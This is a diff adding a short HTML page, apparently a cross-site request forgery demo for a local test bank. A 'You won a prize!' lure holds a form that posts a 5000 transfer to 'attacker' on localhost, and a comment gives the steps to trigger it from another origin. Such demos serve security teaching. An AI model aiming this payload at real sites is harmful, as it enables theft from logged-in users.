@@ -1,0 +1,6 @@
+<!doctype html>
+<title>You won a prize!</title>
+<!-- Log in to the bank first, then open this from another origin (port 9000). -->
+<form method="post" action="http://localhost:8000/users/me/transfer?to=attacker&amp;amount=5000">
+  <button>Claim prize</button>
+</form>
